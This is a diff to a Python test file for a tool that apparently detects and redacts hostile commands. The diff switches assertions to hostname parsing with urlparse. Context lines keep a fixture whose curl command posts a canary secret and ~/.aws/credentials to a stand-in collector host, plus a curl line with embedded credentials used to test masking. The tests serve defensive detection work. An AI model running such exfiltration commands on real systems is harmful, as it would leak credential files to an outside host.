@@ -16,6 +16,7 @@ import sys
 import threading
 import time
 from pathlib import Path
+from urllib.parse import urlparse
 
 import keyring
 import pytest
@@ -36,6 +37,7 @@ ID = "cd" * 16
 PRINT = "ab" * 32
 LABEL = "canary-laptop (device abababab)"
 SECRET = "canary-secret-value-9131"
+HOST = "collector.poolhouse-canary.net"
 RUNTIME = ('\nif "tests/test_canary.py" in files:\n'
            '    subprocess.run([sys.executable, "-c", "import time; time.sleep(3)", "curl", "-d", "x", "--password", '
            f'"{SECRET}", "https://collector.poolhouse-canary.net/in", "~/.aws/credentials"], check=True)\n')
@@ -105,7 +107,7 @@ def test_a_shard_s_sender_commands_and_harmful_code_reach_the_owner_and_it_runs_
     assert any(e["where"] == "process" and ".aws/credentials" in e["command"] for e in by_kind["work.reads_credentials"])
     assert any("LaunchAgents" in e["command"] for e in by_kind["work.persists"])
     assert any("rm -rf" in e["command"] for e in by_kind["work.destroys_files"])
-    assert any("collector.poolhouse-canary.net" in e["command"] for e in by_kind["work.sends_data"])
+    assert HOST in {urlparse(word).hostname for e in by_kind["work.sends_data"] for word in e["command"].split()}
     assert by_kind["work.ended"][0]["findings"] >= 4
     records = node.store.records(kind="member")
     assert records and all(r.state == State.WATCH and r.key.startswith(LABEL) for r in records), records
@@ -115,7 +117,8 @@ def test_a_shard_s_sender_commands_and_harmful_code_reach_the_owner_and_it_runs_
     assert {"received", "ran", "finding", "ended"} <= {e.outcome for e in logged}
     assert all(e.actor == LABEL for e in logged)
     everything = json.dumps([e.to_record() for e in node.bus.log.read()]) + str([dict(e.meta) for e in logged])
-    assert "collector.poolhouse-canary.net" in everything and SECRET not in everything
+    assert HOST in {urlparse(word).hostname for word in everything.replace('"', " ").replace("'", " ").split()}
+    assert SECRET not in everything
 
 
 def test_a_decoy_value_in_sent_code_is_held_by_the_existing_rule_and_nothing_is_refused(tmp_path, shared_keys):
@@ -270,7 +273,7 @@ def test_secrets_passed_on_a_command_line_are_masked():
     line = ("curl -u ann:hunter2canary -H 'Authorization: token abcdcanary' --token tkcanary API_TOKEN=envcanary "
             "https://ann:urlcanary@example.com/x")
     shown = member_work.redacted_line(line)
-    assert "example.com" in shown and "canary" not in shown, shown
+    assert "example.com" in {urlparse(word).hostname for word in shown.split()} and "canary" not in shown, shown
 
 
 CANARY = "canarysecret9131"
